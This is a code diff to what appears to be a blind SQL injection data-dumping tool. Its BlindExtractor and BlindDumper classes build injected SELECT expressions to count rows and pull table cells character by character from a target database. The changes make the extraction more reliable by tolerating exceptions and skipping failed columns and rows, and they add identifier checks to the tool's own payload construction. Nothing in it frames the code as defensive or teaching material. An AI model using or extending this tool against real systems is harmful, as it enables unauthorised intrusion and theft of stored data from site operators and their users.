@@ -28,6 +28,9 @@ from typing import Dict, List, Optional, Tuple, Callable, Awaitable
 from urllib.parse import urlparse
 
 import aiohttp
+
+# Regex to validate SQL identifiers (table/column names) — prevent injection
+_SAFE_SQL_IDENT = re.compile(r'^[a-zA-Z0-9_]{1,128}$')
 from loguru import logger
 
 from sqli_scanner import SQLiResult, SQLiScanner
@@ -399,7 +402,7 @@ class BlindExtractor:
                         _chars_ok += 1
                         self.stats.chars_extracted += 1
             
-            await asyncio.gather(*[_extract_pos(i) for i in range(1, length + 1)])
+            await asyncio.gather(*[_extract_pos(i) for i in range(1, length + 1)], return_exceptions=True)
             
             # Replace None with '?' for failed positions
             return "".join(c if c is not None else '?' for c in results)
@@ -1092,12 +1095,17 @@ class BlindDumper:
     async def _get_row_count(self, ext: BlindExtractor, dbms: str,
                               table: str, db_name: str) -> int:
         """Get the number of rows in a table."""
+        if not _SAFE_SQL_IDENT.match(table):
+            return 0
         return await ext.extract_int(f"(SELECT COUNT(*) FROM {table})", max_val=10000)
 
     # ==================== DATA EXTRACTION ====================
 
     def _build_row_col_expr(self, dbms: str, table: str, col: str, row_idx: int) -> str:
         """v5.0: Build the SQL expression to extract a single cell value."""
+        # Validate identifiers to prevent injection
+        if not _SAFE_SQL_IDENT.match(table) or not _SAFE_SQL_IDENT.match(col):
+            return "(SELECT NULL)"
         if dbms in ("mysql", "", "sqlite"):
             return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
         elif dbms == "mssql":
@@ -1134,15 +1142,18 @@ class BlindDumper:
                 value = await ext.extract_string(expr, max_len=self.max_string_len)
                 return col, value
         
-        results = await asyncio.gather(*[extract_col(c) for c in columns])
+        results = await asyncio.gather(*[extract_col(c) for c in columns], return_exceptions=True)
         
         row = {}
         empty = True
-        for col, value in results:
+        for r in results:
+            if isinstance(r, Exception):
+                logger.debug(f"[BlindDumper] Column extract error: {r}")
+                continue
+            col, value = r
             row[col] = value
             if value:
                 empty = False
-        
         return None if empty else row
 
     async def _extract_rows(self, ext: BlindExtractor, dbms: str, db_name: str,
@@ -1174,8 +1185,10 @@ class BlindDumper:
                     return idx, row
             
             batch_results = await asyncio.gather(
-                *[extract_row_wrapper(i) for i in range(batch_start, batch_end)]
+                *[extract_row_wrapper(i) for i in range(batch_start, batch_end)],
+                return_exceptions=True,
             )
+            batch_results = [r for r in batch_results if not isinstance(r, Exception)]
             
             # Process batch results in order
             found_empty = False
